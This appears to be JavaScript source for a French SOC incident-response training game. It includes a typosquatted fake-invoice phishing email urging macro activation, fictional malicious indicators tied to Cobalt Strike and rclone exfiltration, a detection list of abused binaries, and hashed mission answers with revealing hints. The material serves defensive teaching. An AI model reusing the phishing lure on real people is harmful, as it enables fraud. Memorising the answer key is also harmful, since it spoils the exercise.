+Received: from mx2.enedis-pro.fr ([91.208.184.12]) by mx.helios-energie.fr with ESMTPS id 7Hc2k; Mon, 30 Nov 2026 08:41:09 +0100
+Authentication-Results: mx.helios-energie.fr; spf=pass smtp.mailfrom=enedis-pro.fr; dkim=pass header.d=enedis-pro.fr; dmarc=pass
+From: Enedis Pro <newsletter@enedis-pro.fr>
+To: p.roussel@helios-energie.fr
+Subject: Bulletin réseau — novembre
+Message-ID: <a81f9c2@mx2.enedis-pro.fr>`,
+  body:"Bonjour,<br><br>Retrouvez ce mois-ci les travaux planifiés sur le réseau HTA de votre secteur et le calendrier des coupures programmées.<br><br>L'équipe Enedis Pro",att:""},
+ {id:2,from:"j.durand@helios-energie.fr",to:"it-team@helios-energie.fr",subj:"Rappel : scan de vulnérabilités ce matin (CHG-4471)",date:"Mon, 30 Nov 2026 09:02:55 +0100",
+  hdr:`Received: from EXCH-01.helios.local (10.20.1.8) by mx.helios-energie.fr; Mon, 30 Nov 2026 09:02:55 +0100
+From: Jérôme Durand <j.durand@helios-energie.fr>
+To: it-team@helios-energie.fr
+Subject: Rappel : scan de vulnérabilités ce matin (CHG-4471)`,
+  body:"Salut l'équipe,<br><br>Petit rappel : le scan Nessus mensuel tourne ce matin entre 09h30 et 11h00 depuis WS-IT-01 (10.20.2.15). Le SOC est prévenu, pas d'inquiétude si des alertes de scan remontent.<br><br>Je passe aussi en RDP sur un poste de la compta vers 10h pour un ticket Excel.<br><br>Jérôme",att:""},
+ {id:3,from:"factures@he1ios-energie.fr",to:"c.marchand@helios-energie.fr",subj:"URGENT - Facture impayée n°2026-11-0847",date:"Mon, 30 Nov 2026 09:12:44 +0100",
+  hdr:`Return-Path: <bounce-7731@mail.he1ios-energie.fr>
+Received: from mail.he1ios-energie.fr (unknown [185.243.115.84]) by mx.helios-energie.fr with ESMTP id 9Kp1x; Mon, 30 Nov 2026 09:12:43 +0100
+Received: from [10.0.3.7] (localhost [127.0.0.1]) by mail.he1ios-energie.fr; Mon, 30 Nov 2026 08:12:40 +0000
+Authentication-Results: mx.helios-energie.fr; spf=softfail smtp.mailfrom=he1ios-energie.fr; dkim=none; dmarc=none
+From: "Service Comptabilité Hélios" <factures@he1ios-energie.fr>
+Reply-To: recouvrement.helios@proton.me
+To: c.marchand@helios-energie.fr
+Subject: URGENT - Facture impayée n°2026-11-0847
+X-Mailer: PHPMailer 6.1.4
+Message-ID: <20261130081240.3321@mail.he1ios-energie.fr>`,
+  body:"Bonjour Mme Marchand,<br><br>Sauf erreur de notre part, la facture n°2026-11-0847 d'un montant de <b>14 380,00 € TTC</b> reste impayée à ce jour.<br><br>Merci d'ouvrir le document joint et de <b>cliquer sur « Activer le contenu »</b> pour afficher le détail des prestations. Sans régularisation sous 24 h, le dossier sera transmis à notre service contentieux.<br><br>Cordialement,<br>Service Comptabilité",att:"Facture_2026-11.xlsm (38 Ko)"},
+];
+
+/* ================= Threat intel ================= */
+const INTEL={
+ "45.137.21.9":{v:"bad",l:"MALVEILLANT",info:[["Type","Adresse IPv4"],["Pays","NL (hébergeur VPS)"],["Réputation","92/100 signalements"],["Tags","c2, cobalt-strike, beacon"],["Vu pour la 1re fois","2026-11-21"],["Note","Team server Cobalt Strike, certificat TLS auto-signé par défaut."]]},
+ "185.243.115.84":{v:"bad",l:"MALVEILLANT",info:[["Type","Adresse IPv4"],["Pays","MD (hébergement « bulletproof »)"],["Tags","phishing, smtp, spam"],["Note","Relais SMTP associé à des campagnes de fausses factures visant la France."]]},
+ "89.44.9.243":{v:"sus",l:"LÉGITIME MAIS RISQUÉ",info:[["Type","Adresse IPv4"],["Propriétaire","MEGA Limited (stockage cloud)"],["Tags","cloud-storage, exfiltration-courante"],["Note","Service légitime, souvent détourné pour l'exfiltration (rclone)."]]},
+ "he1ios-energie.fr":{v:"bad",l:"MALVEILLANT",info:[["Type","Domaine"],["Créé le","2026-11-19 (11 jours)"],["Registrar","NameSilo"],["Tags","typosquat, phishing"],["Note","Imite helios-energie.fr (le « l » remplacé par un « 1 »)."]]},
+ "cdn-update.he1ios-energie.fr":{v:"bad",l:"MALVEILLANT",info:[["Type","Domaine"],["Résout vers","45.137.21.9"],["Tags","payload-delivery, c2"]]},
+ "helios-energie.fr":{v:"ok",l:"LÉGITIME",info:[["Type","Domaine"],["Note","Domaine officiel d'Hélios Énergie."]]},
+ "10.20.2.15":{v:"ok",l:"INTERNE",info:[["Type","Adresse privée"],["Machine","WS-IT-01 — scanner Nessus de l'équipe IT"]]},
+ "10.20.1.50":{v:"ok",l:"INTERNE",info:[["Type","Adresse privée"],["Machine","NAS-BKP-01 — cible des sauvegardes Veeam"]]},
+ "142.116.88.21":{v:"ok",l:"PROPRE",info:[["Type","Adresse IPv4"],["FAI","Bell Canada — résidentiel / hôtel"],["Ville","Montréal, CA"],["Réputation","0 signalement"]]},
+ "9f2c4e81b7a0d3c55e6f12a9087bc4d1e3f56a7b8c9d0e1f2a3b4c5d6e7f8091":{v:"bad",l:"MALVEILLANT",info:[["Type","SHA-256"],["Nom","svchost32.exe"],["Détection","54/72 antivirus"],["Famille","Cobalt Strike Beacon (loader)"]]},
+ "proton.me":{v:"ok",l:"LÉGITIME",info:[["Type","Domaine"],["Note","Messagerie chiffrée grand public. Inhabituel comme Reply-To pour un fournisseur."]]},
+};
+
+/* ================= Missions ================= */
+const H={"m1":["13f85b88ad2466246dd69c1d163bfad516f03dcbfef3698c52d92fd6d5dd127f"],"m2":["04640161a0dda66bd002ee5e500af7d030a23dd4af4e29e41e8713128e92c03d"],"m3":["6cdb86baa988bfe3163b94c56e31b4cd757569fe5d870359e9891a6266625401"],"m4":["3ef29b7ea0d1b1a223270a65ae7d98051188510d25a8e916084817a7739c628f","710016ee8772b5c1e0871e350ea41a5525c7453619e673de00a5796d1bfdbd1b"],"m5":["cdf4237cba9ecd4ef6d2f6e2a7f32a371ffbe9252697fecf4093a24a01bcdf20","869584b5660c73ad8ba121f5ab696b3ef95465d39528028dde27043a882e5c01"],"m6":["32e0a3ffe4aa9839d2e3817a7de6366bafe6a0d17e00d96332c56ea92d3d7789","79820c772291d73811c7a09abd556eb881b149493d0cba1eeaf2f9ee10dc035d","6b68faf71b5e4777bc41c1d170b39ac835bbefdf73a7a0566a05dcac65c7b978"],"m7":["be098c0ee3c3f276322969d501c79c9aeb3db9f7e07021acae9f767cd3c4c3bc"],"m8":["8a492438815bea2bb14bbcba394ef9953e1843f980ef96487daaa5a63ba686a7","522ada041570dd3db88e4aba0fc83afd338fb2e51560149663d6d044774fca8a","23171ef2b45fa6d2137113e9c3a8f14bfbf9cf92e6d5769a8bda055214134ac7","e001932eb7c47a2a34bc5e114d59e7bc1aa9ae5fdd9e97e2c8bc5ad6725e2f78"],"m9":["bfcbb93ebb6e68c0875c0421830db6d2112ce8f3efcd4002485c990c153fa021"],"m10":["4df07b558177b972dc36abf0961663b27b045e094fc1ec6e3b5144a85da1a708","7eb6ef518339f195306375262968c2faf47a1e9ca11ac366b630ed2ed2e83262"],"m11":["0ae5c4cb4e09a6db6224842b6caa0811ce44015b81f0b1e2e9926a472f7bf71b","cfd35a8f36cee4daa660421d38a0dc3b635564063d14651c8e05a298994dd8d1"],"m12":["c6e42c1cbb7560becd0af0239264130f8947f3310606e95ada7c43b5cced6ae6","5f3a65bc0969c57bda0c2cbc0b1248797872e67d156e8b51694a15d501467a8d","bc4e3d0e07e75d157e38b49bb28a2f0865d54edc05c3a4450953384d23949b95"],"m13":["c07c4a189468e2528028eb7971f5b21b1a6dba565b926db5077af99f19e2513b"]};
+
+const MISSIONS=[
+ {ch:"Phase 1 — Triage",id:"m1",pts:150,type:"triage",title:"Vrai ou faux positif ?",
+  q:"Classe les 9 alertes de la file en <b>vrai positif (TP)</b> ou <b>faux positif (FP)</b> depuis l'onglet <i>Alertes</i>, puis valide ici. L'onglet <i>Contexte</i> t'évitera de paniquer pour rien.",
+  hints:["Un faux positif, c'est une alerte techniquement juste mais qui correspond à une activité prévue ou légitime. Cherche les changements planifiés et les déplacements.","Il y a 5 vrais positifs et 4 faux positifs."]},
+ {ch:"Phase 2 — Accès initial",id:"m2",pts:100,title:"L'expéditeur",
+  q:"Quelle est l'adresse e-mail complète de l'expéditeur du message piégé ?",
+  hints:["Onglet Courriels : regarde bien le nom de domaine, lettre par lettre."]},
+ {ch:"",id:"m3",pts:100,title:"Le relais SMTP",
+  q:"Quelle est l'adresse IP du serveur qui a remis ce message à la passerelle d'Hélios ?",
+  hints:["Dans les en-têtes, les lignes <code>Received:</code> se lisent de bas en haut. Celle qui t'intéresse est reçue par <code>mx.helios-energie.fr</code>."]},
+ {ch:"Phase 3 — Exécution & persistance",id:"m4",pts:100,title:"Qui a lancé PowerShell ?",
+  q:"Sur WS-COMPTA-07, quel processus est le parent du <code>powershell.exe</code> suspect ?",
+  hints:["Dans l'explorateur de logs : <code>host:WS-COMPTA-07 event_id:4688</code>"]},
+ {ch:"",id:"m5",pts:100,title:"Commande encodée",
+  q:"Décode l'argument <code>-enc</code> de PowerShell. Quelle URL complète le script télécharge-t-il ?",
+  hints:["C'est du Base64, mais PowerShell encode la chaîne en UTF-16LE avant. Un octet nul entre chaque caractère, c'est normal.","CyberChef : From Base64 puis Decode text (UTF-16LE)."]},
+ {ch:"",id:"m6",pts:100,title:"Persistance",
+  q:"Quel est le nom de la tâche planifiée créée par l'attaquant pour survivre au redémarrage ?",
+  hints:["L'événement Windows 4698 signale la création d'une tâche planifiée."]},
+ {ch:"Phase 4 — Commande & contrôle",id:"m7",pts:100,title:"Le serveur C2",
+  q:"Quelle adresse IP externe le malware contacte-t-il en boucle ?",
+  hints:["Filtre le pare-feu sur la source <code>10.20.4.37</code> et repère la destination qui revient sans cesse."]},
+ {ch:"",id:"m8",pts:100,title:"Rythme cardiaque",
+  q:"Quel est l'intervalle du beacon, en secondes ?",
+  hints:["Compare les horodatages de deux connexions consécutives vers le C2."]},
+ {ch:"Phase 5 — Vol d'identifiants & mouvement latéral",id:"m9",pts:100,title:"MITRE ATT&CK",
+  q:"Quel est l'identifiant MITRE ATT&CK (sous-technique) du vol d'identifiants observé à 10h04 ?",
+  hints:["Dump de la mémoire d'un processus Windows bien précis… Cherche « OS Credential Dumping » sur attack.mitre.org.","Format attendu : Txxxx.xxx"]},
+ {ch:"",id:"m10",pts:100,title:"Le compte volé",
+  q:"Quel compte à privilèges l'attaquant a-t-il réutilisé pour rebondir sur le serveur de fichiers ?",
+  hints:["Pourquoi des identifiants admin se trouvaient-ils dans la mémoire du poste ? Regarde ce qui s'est passé entre 09h55 et 10h01.","<code>host:SRV-FILE-01 event_id:4624</code>"]},
+ {ch:"Phase 6 — Exfiltration",id:"m11",pts:100,title:"L'outil",
+  q:"Quel outil a servi à exfiltrer les données ?",
+  hints:["Un service a été installé sur SRV-FILE-01 (événement 7045)."]},
+ {ch:"",id:"m12",pts:100,title:"Les données",
+  q:"Quel partage réseau (ou dossier) a été exfiltré ?",
+  hints:["Regarde l'événement 5140 ou la ligne de commande de l'outil d'exfiltration."]},
+ {ch:"Phase 7 — Réponse",id:"m13",pts:200,type:"multi",title:"Confinement",
+  q:"Le RSSI te demande quoi faire <b>maintenant</b>. Coche <b>toutes</b> les actions appropriées, et seulement celles-là.",
+  opts:[["a","Isoler WS-COMPTA-07 et SRV-FILE-01 du réseau via l'EDR (sans les éteindre)"],
+        ["b","Désactiver adm_jdurand et réinitialiser ses mots de passe ainsi que celui de c.marchand"],
+        ["c","Bloquer 45.137.21.9, 89.44.9.243 et le domaine he1ios-energie.fr sur le proxy et le pare-feu"],
+        ["d","Éteindre immédiatement les deux machines compromises"],
+        ["e","Capturer la mémoire vive et collecter les artefacts avant toute remédiation"],
+        ["f","Réinstaller tout de suite les deux machines pour repartir sur une base saine"],
+        ["g","Répondre à l'expéditeur pour lui signaler que l'attaque est détectée"],
+        ["h","Désactiver tous les comptes utilisateurs de l'entreprise"]],
+  hints:["Contenir sans détruire les preuves. Une machine éteinte perd sa RAM, et la RAM contient souvent la configuration du beacon.","4 bonnes réponses."]},
+];
+
+/* ================= État ================= */
+let S=store.get("state",{pseudo:"",solved:{},hints:{},triage:{},score:0,tab:"alerts"});
+function save(){store.set("state",S)}
+function recompute(){let s=0;MISSIONS.forEach(m=>{if(S.solved[m.id])s+=m.pts;s-=(S.hints[m.id]||0)*25});S.score=Math.max(0,s);document.getElementById("score").textContent=S.score}
+function toast(msg){const t=document.getElementById("toast");t.innerHTML=msg;t.classList.add("show");clearTimeout(t._h);t._h=setTimeout(()=>t.classList.remove("show"),2600)}
+function esc(s){return String(s).replace(/[&<>"]/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c]))}
+
+/* ================= Navigation ================= */
+const TABS=[["alerts","🚨","Alertes"],["logs","🔎","Explorateur de logs"],["mail","✉️","Courriels"],["endpoint","🖥️","Endpoints"],["intel","🛰️","Threat intel"],["context","📋","Contexte"],["sep"],["missions","🎯","Missions"]];
+function renderNav(){
+  const pending=ALERTS.filter(a=>!S.triage[a.id]).length;
+  const done=MISSIONS.filter(m=>S.solved[m.id]).length;
+  document.getElementById("nav").innerHTML=TABS.map(t=>t[0]==="sep"?'<div class="sep"></div>':
+    `<button class="${S.tab===t[0]?"on":""}" data-tab="${t[0]}"><span>${t[1]}</span><span class="lbl">${t[2]}</span>${t[0]==="alerts"&&pending?`<span class="badge">${pending}</span>`:""}${t[0]==="missions"?`<span class="badge" style="background:var(--panel2);color:var(--acc)">${done}/${MISSIONS.length}</span>`:""}</button>`).join("");
+  document.querySelectorAll("nav button").forEach(b=>b.onclick=()=>{S.tab=b.dataset.tab;save();render()});
+}
+function render(){renderNav();recompute();const f={alerts:vAlerts,logs:vLogs,mail:vMail,endpoint:vEndpoint,intel:vIntel,context:vContext,missions:vMissions}[S.tab];document.getElementById("main").innerHTML="";f(document.getElementById("main"));window.scrollTo(0,0)}
+
+/* ================= Vue : Alertes ================= */
+function vAlerts(el){
+  el.innerHTML=`<h2>File d'alertes</h2><p class="desc">Clique sur une alerte pour voir le détail, puis qualifie-la. Pense à pivoter dans les logs avant de trancher.</p>
+  <div class="panel" style="padding:0"><table><thead><tr><th>ID</th><th>Heure</th><th>Sévérité</th><th>Règle</th><th>Entité</th><th>Qualification</th></tr></thead><tbody>
+  ${ALERTS.map(a=>`<tr class="click" data-a="${a.id}"><td class="mono">${a.id}</td><td class="mono">${a.t}</td><td><span class="sev ${a.sev}">${{crit:"CRITIQUE",high:"HAUTE",med:"MOYENNE",low:"BASSE"}[a.sev]}</span></td><td>${a.rule}</td><td class="mono" style="font-size:12px">${a.host}</td>
+  <td><div class="tri"><button class="tp ${S.triage[a.id]==="T"?"on":""}" data-q="T" data-id="${a.id}">TP</button><button class="fp ${S.triage[a.id]==="F"?"on":""}" data-q="F" data-id="${a.id}">FP</button></div></td></tr>
+  <tr id="d-${a.id}" style="display:none"><td colspan="6"><div class="alert-detail">${a.d}<br><button class="btn ghost small" style="margin-top:8px" data-pivot="${a.id}">🔎 Pivoter dans les logs</button></div></td></tr>`).join("")}
+  </tbody></table></div>
+  <p class="desc">Qualifiées : ${Object.keys(S.triage).length}/${ALERTS.length}. Valide ta qualification dans <a href="#" id="goM">Missions → Phase 1</a>.</p>`;
+  el.querySelectorAll("tr.click").forEach(r=>r.onclick=e=>{if(e.target.closest(".tri"))return;const d=document.getElementById("d-"+r.dataset.a);d.style.display=d.style.display==="none"?"":"none"});
+  el.querySelectorAll(".tri button").forEach(b=>b.onclick=()=>{S.triage[b.dataset.id]=b.dataset.q;save();render()});
+  const piv={"A-101":"source:mail","A-102":"host:WS-COMPTA-07 process:powershell","A-103":"src_ip:10.20.2.15","A-104":"user:r.lefevre","A-105":"lsass","A-106":"source:vpn","A-107":"user:adm_jdurand","A-108":"src_ip:10.20.1.20","A-109":"src_ip:10.20.1.10 source:firewall"};
+  el.querySelectorAll("[data-pivot]").forEach(b=>b.onclick=()=>{S.query=piv[b.dataset.pivot];S.tab="logs";save();render()});
+  document.getElementById("goM").onclick=e=>{e.preventDefault();S.tab="missions";save();render()};
+}
+
+/* ================= Vue : Logs ================= */
+const FIELDS=["source","host","event_id","user","process","parent","cmd","src_ip","dst_ip","dst_port","query","url","action","app","task_name","share"];
+function summary(l){
+  switch(l.source){
+    case"winlog":return `[${l.event_id}] ${l.host} · ${l.user||""} · ${l.cmd?l.cmd:l.msg}`;
+    case"proxy":return `${l.src_ip} (${l.user}) ${l.method} ${l.url} → ${l.status} · out ${l.bytes_out} o`;
+    case"firewall":return `${l.src_ip}${ipToHost[l.src_ip]?" ("+ipToHost[l.src_ip]+")":""} → ${l.dst_ip}:${l.dst_port} ${l.action.toUpperCase()} · out ${Number(l.bytes_out).toLocaleString("fr-FR")} o${l.app?" · "+l.app:""}`;
+    case"dns":return `${l.src_ip} (${l.host}) ? ${l.query} → ${l.answer}`;
+    case"mail":return `${l.from} → ${l.to} · « ${l.subject} »${l.attachment?" · 📎 "+l.attachment:""} · ${l.verdict}`;
+    case"vpn":return `${l.user} depuis ${l.src_ip} (${l.city}, ${l.country}) · MFA ${l.mfa} · ${l.result}`;
+  }
+}
+function matchQuery(l,q){
+  const toks=q.match(/(-?\w+:"[^"]*"|-?"[^"]*"|\S+)/g)||[];
+  const raw=JSON.stringify(l).toLowerCase().replace(/\\\\/g,"\\");
+  for(let tk of toks){
+    let neg=false;if(tk[0]==="-"&&tk.length>1){neg=true;tk=tk.slice(1)}
+    let ok;const m=tk.match(/^(\w+):(.*)$/);
+    if(m&&FIELDS.concat(["channel","target_file","target_process","service_name","image_path","from","to","subject","attachment","country","user_agent"]).includes(m[1])){
+      const v=m[2].replace(/^"|"$/g,"").toLowerCase();const f=l[m[1]];
+      ok=f!==undefined&&String(f).toLowerCase().includes(v);
+    }else{ok=raw.includes(tk.replace(/^"|"$/g,"").toLowerCase())}
+    if(neg)ok=!ok;if(!ok)return false;
+  }
+  return true;
+}
+function vLogs(el){
+  const q=S.query||"";
+  el.innerHTML=`<h2>Explorateur de logs</h2><p class="desc">${LOGS.length} événements · sources : Windows/Sysmon, proxy, pare-feu, DNS, passerelle mail, VPN. Syntaxe : <code>champ:valeur</code>, texte libre, <code>-</code> pour exclure, guillemets pour les espaces.</p>
+  <div class="qbar"><input id="q" value="${esc(q)}" placeholder='ex. host:WS-COMPTA-07 event_id:4688 -process:chrome' spellcheck="false"><button class="btn" id="go">Rechercher</button><button class="btn ghost" id="clr">Effacer</button></div>
+  <div class="chips">${["source:winlog","source:proxy","source:firewall","source:dns","source:mail","source:vpn","event_id:4688","event_id:4624","event_id:4625","event_id:4698","event_id:7045","-app:nessus-scan","dst_ip:45.137.21.9"].map(c=>`<button data-c="${c}">${c}</button>`).join("")}</div>
+  <div class="count" id="cnt"></div>
+  <div class="panel" style="padding:0;overflow-x:auto"><table class="logtable"><thead><tr><th>#</th><th>Horodatage</th><th>Source</th><th>Résumé</th></tr></thead><tbody id="lb"></tbody></table></div>
+  <p class="desc">Champs disponibles : ${FIELDS.map(f=>`<code>${f}</code>`).join(" ")}</p>`;
+  const run=()=>{S.query=document.getElementById("q").value.trim();save();
+    const res=LOGS.filter(l=>matchQuery(l,S.query));const shown=res.slice(0,300);
+    document.getElementById("cnt").textContent=`${res.length} résultat(s)${res.length>300?" · 300 premiers affichés, affine ta requête":""}`;
+    document.getElementById("lb").innerHTML=shown.map(l=>`<tr class="click" data-id="${l.id}"><td>${l.id}</td><td>${l.t.replace("T"," ")}</td><td><span class="tag ${l.source}">${l.source}</span></td><td class="sum">${esc(summary(l))}</td></tr><tr id="r-${l.id}" style="display:none"><td colspan="4"><pre class="raw">${esc(JSON.stringify(l,null,2))}</pre></td></tr>`).join("");
+    document.querySelectorAll("#lb tr.click").forEach(r=>r.onclick=()=>{const d=document.getElementById("r-"+r.dataset.id);d.style.display=d.style.display==="none"?"":"none"});
+  };
+  document.getElementById("go").onclick=run;
+  document.getElementById("q").onkeydown=e=>{if(e.key==="Enter")run()};
+  document.getElementById("clr").onclick=()=>{document.getElementById("q").value="";run()};
+  el.querySelectorAll(".chips button").forEach(b=>b.onclick=()=>{const i=document.getElementById("q");i.value=(i.value+" "+b.dataset.c).trim();run()});
+  run();
+}
+
+/* ================= Vue : Courriels ================= */
+function vMail(el){
+  const cur=S.mail||3;const m=MAILS.find(x=>x.id===cur);
+  el.innerHTML=`<h2>Passerelle de messagerie</h2><p class="desc">Messages remontés par la passerelle sur la période. Affiche les en-têtes bruts pour analyser l'origine.</p>
+  <div class="grid2" style="grid-template-columns:300px 1fr">
+   <div class="panel mail-list" style="padding:0">${MAILS.map(x=>`<div class="m ${x.id===cur?"on":""}" data-m="${x.id}"><b>${esc(x.subj)}</b><small>${esc(x.from)}</small></div>`).join("")}</div>
+   <div class="panel"><div class="kv" style="margin-bottom:12px"><div>De</div><div class="mono">${esc(m.from)}</div><div>À</div><div class="mono">${esc(m.to)}</div><div>Date</div><div class="mono">${m.date}</div><div>Objet</div><div>${esc(m.subj)}</div></div>
+    <div class="mail-body">${m.body}</div>${m.att?`<div class="attach">📎 ${m.att}</div>`:""}
+    <div style="margin-top:16px"><button class="btn ghost small" id="hb">Afficher les en-têtes bruts</button><pre class="raw" id="hdr" style="display:none">${esc(m.hdr)}</pre></div></div>
+  </div>`;
+  el.querySelectorAll("[data-m]").forEach(d=>d.onclick=()=>{S.mail=+d.dataset.m;save();render()});
+  document.getElementById("hb").onclick=()=>{const h=document.getElementById("hdr");h.style.display=h.style.display==="none"?"":"none"};
+}
+
+/* ================= Vue : Endpoints (arbre de processus) ================= */
+function vEndpoint(el){
+  const hosts=["WS-COMPTA-07","SRV-FILE-01","WS-COMPTA-02"];const h=S.ep||hosts[0];
+  const procs=LOGS.filter(l=>l.source==="winlog"&&l.event_id===4688&&l.host===h);
+  const bad=["powershell.exe","svchost32.exe","rundll32.exe","schtasks.exe","rclone.exe","whoami.exe","net.exe","nltest.exe"];
+  // regroupe par parent
+  const roots={};procs.forEach(p=>{(roots[p.parent]=roots[p.parent]||[]).push(p)});
+  const seen=new Set();
+  function node(p,depth){if(seen.has(p.id)||depth>6)return"";seen.add(p.id);
+    const kids=(roots[p.process]||[]).filter(k=>k.t>=p.t);
+    return `<div class="node"><span class="proc ${bad.includes(p.process.toLowerCase())?"bad":""}">${esc(p.process)}</span> <span class="meta">${p.t.slice(11)} · ${esc(p.user)}</span><div class="meta" style="padding-left:4px;word-break:break-all">${esc(p.cmd)}</div>${kids.map(k=>node(k,depth+1)).join("")}</div>`}
+  let treeHtml="";
+  procs.forEach(p=>{if(!seen.has(p.id))treeHtml+=`<div><span class="proc meta">${esc(p.parent)}</span>${node(p,0)}</div>`});
+  el.innerHTML=`<h2>Télémétrie EDR</h2><p class="desc">Arbre des processus reconstitué à partir des événements 4688. En rouge : binaires souvent abusés par les attaquants (ça ne veut pas dire qu'ils sont malveillants à chaque fois).</p>
+  <div class="chips">${hosts.map(x=>`<button data-h="${x}" style="${x===h?"border-color:var(--acc);color:var(--txt)":""}">${x}</button>`).join("")}</div>
+  <div class="panel tree">${treeHtml||"<span class='meta'>Aucun processus remonté.</span>"}</div>`;
+  el.querySelectorAll("[data-h]").forEach(b=>b.onclick=()=>{S.ep=b.dataset.h;save();render()});
+}
+
+/* ================= Vue : Threat intel ================= */
+function vIntel(el){
+  el.innerHTML=`<h2>Threat intelligence</h2><p class="desc">Interroge la base de réputation interne : IP, domaine ou hash SHA-256.</p>
+  <div class="qbar"><input id="ioc" placeholder="ex. 8.8.8.8, exemple.fr, hash…" spellcheck="false"><button class="btn" id="lk">Analyser</button></div><div id="ir"></div>`;
+  const go=()=>{const v=document.getElementById("ioc").value.trim().toLowerCase();const r=INTEL[v];const o=document.getElementById("ir");
+    if(!v){o.innerHTML="";return}
+    if(!r){o.innerHTML=`<div class="panel"><span class="verdict unk">INCONNU</span> <span class="mono" style="margin-left:8px">${esc(v)}</span><p class="desc" style="margin-top:10px">Aucune donnée pour cet indicateur. Ça ne veut pas dire qu'il est sain.</p></div>`;return}
+    o.innerHTML=`<div class="panel"><span class="verdict ${r.v}">${r.l}</span> <span class="mono" style="margin-left:8px">${esc(v)}</span><div class="kv" style="margin-top:14px">${r.info.map(([k,x])=>`<div>${k}</div><div>${esc(x)}</div>`).join("")}</div></div>`};
+  document.getElementById("lk").onclick=go;document.getElementById("ioc").onkeydown=e=>{if(e.key==="Enter")go()};
+}
+
+/* ================= Vue : Contexte ================= */
+function vContext(el){
+  el.innerHTML=`<h2>Contexte</h2><p class="desc">Ce qu'un bon analyste vérifie avant d'escalader.</p>
+  <div class="grid2">
+   <div class="panel"><h3 style="margin-top:0;font-size:15px">📅 Changements planifiés</h3><table><tr><th>Réf.</th><th>Quand</th><th>Description</th></tr>
+    <tr><td class="mono">CHG-4471</td><td class="mono">30/11 09:30–11:00</td><td>Scan de vulnérabilités Nessus mensuel depuis WS-IT-01 (10.20.2.15)</td></tr>
+    <tr><td class="mono">CHG-4460</td><td class="mono">Tous les jours 10:00</td><td>Sauvegarde Veeam incrémentale SRV-BACKUP-01 → NAS-BKP-01 (10.20.1.50). Volume habituel : 2 à 5 Go</td></tr>
+    <tr><td class="mono">CHG-4475</td><td class="mono">02/12 22:00</td><td>Mise à jour firmware des switchs cœur</td></tr></table></div>
+   <div class="panel"><h3 style="margin-top:0;font-size:15px">🧳 Absences & déplacements (RH)</h3><table><tr><th>Utilisateur</th><th>Période</th><th>Note</th></tr>
+    <tr><td class="mono">t.nguyen</td><td class="mono">27/11 → 04/12</td><td>Salon Energy Expo, Montréal (Canada). Poste WS-DIR-01 emporté.</td></tr>
+    <tr><td class="mono">m.henry</td><td class="mono">30/11 → 11/12</td><td>Congés</td></tr></table></div>
+   <div class="panel"><h3 style="margin-top:0;font-size:15px">🎫 Tickets support du jour</h3><table><tr><th>Réf.</th><th>Heure</th><th>Description</th></tr>
+    <tr><td class="mono">INC-9921</td><td class="mono">09:50</td><td>c.marchand : « Excel plante quand j'ouvre une facture ». Pris en charge par j.durand (RDP avec son compte admin).</td></tr>
+    <tr><td class="mono">INC-9918</td><td class="mono">08:20</td><td>r.lefevre : imprimante RH hors ligne.</td></tr></table></div>
+   <div class="panel"><h3 style="margin-top:0;font-size:15px">👥 Comptes à privilèges</h3><table><tr><th>Compte</th><th>Titulaire</th><th>Groupes</th></tr>
+    <tr><td class="mono">adm_jdurand</td><td>Jérôme Durand (IT)</td><td>Admins du domaine</td></tr>
+    <tr><td class="mono">adm_slambert</td><td>Sophie Lambert (IT)</td><td>Admins du domaine</td></tr>
+    <tr><td class="mono">svc_veeam</td><td>Compte de service</td><td>Backup Operators</td></tr></table></div>
+  </div>
+  <div class="panel" style="padding:0"><table><thead><tr><th>Machine</th><th>IP</th><th>OS</th><th>Propriétaire / rôle</th><th>Criticité</th></tr></thead><tbody>
+  ${ASSETS.map(a=>`<tr><td class="mono">${a.host}</td><td class="mono">${a.ip}</td><td>${a.os}</td><td>${a.owner}</td><td>${a.crit}</td></tr>`).join("")}</tbody></table></div>`;
+}
+
+/* ================= Vue : Missions ================= */
+function norm(s){return s.trim().toLowerCase().replace(/^["'`]+|["'`]+$/g,"").replace(/\s+/g," ")}
+function check(id,val){const h=sha256(utf8("helios:"+id+":"+val));return H[id].includes(h)}
+function vMissions(el){
+  const done=MISSIONS.filter(m=>S.solved[m.id]).length;const all=done===MISSIONS.length;
+  let html=`<h2>Missions</h2><p class="desc">Réponds dans l'ordre que tu veux. Chaque indice coûte 25 points. La casse n'a pas d'importance.</p>
+  <div class="progress"><div style="width:${done/MISSIONS.length*100}%"></div></div><div class="count">${done}/${MISSIONS.length} missions · ${S.score} pts</div>`;
+  if(all){
+    const sig=sha256(utf8((S.pseudo||"analyste")+"|"+MISSIONS.map(m=>S.solved[m.id]).join("|"))).slice(0,12);
+    html+=`<div class="final"><h3 style="margin:0 0 6px">🛡️ Incident contenu</h3>
+    <p style="margin:0;color:#b9c7d6">Bravo ${esc(S.pseudo||"analyste")} ! Tu as reconstitué toute la kill chain : phishing par typosquat → macro Excel → PowerShell encodé → beacon Cobalt Strike → dump LSASS → réutilisation du compte admin → exfiltration rclone vers MEGA.</p>
+    <div class="flag">HELIOS{${sig}}</div><div class="count">Score final : ${S.score} pts · flag propre à ton identifiant et à tes réponses</div>
+    <button class="btn ghost small" id="rep">📄 Générer le rapport d'incident</button><pre class="raw" id="repo" style="display:none;margin-top:10px"></pre></div>`;
+  }
+  let lastCh="";
+  MISSIONS.forEach((m,i)=>{
+    if(m.ch&&m.ch!==lastCh){html+=`<div class="chapter">${m.ch}</div>`;lastCh=m.ch}
+    const ok=!!S.solved[m.id];const nh=S.hints[m.id]||0;
+    html+=`<div class="mission ${ok?"done":""}" id="M-${m.id}"><div class="head"><span class="num">#${String(i+1).padStart(2,"0")}</span><b>${m.title}</b><span class="pts">${ok?"✅ ":""}${m.pts} pts</span></div><div class="q">${m.q}</div>`;
+    if(m.type==="triage"){
+      const str=ALERTS.map(a=>S.triage[a.id]||"·").join("");
+      html+=`<div class="mono" style="margin-bottom:8px;color:var(--mute)">Ta qualification : ${ALERTS.map(a=>`${a.id.slice(2)}=<b style="color:${S.triage[a.id]==="T"?"#ff8a8a":S.triage[a.id]==="F"?"#6fe3a5":"var(--mute)"}">${S.triage[a.id]==="T"?"TP":S.triage[a.id]==="F"?"FP":"?"}</b>`).join(" ")}</div>
+      ${ok?"":`<button class="btn small" data-sub="${m.id}" ${str.includes("·")?"disabled":""}>Valider le triage</button>`}`;
+    }else if(m.type==="multi"){
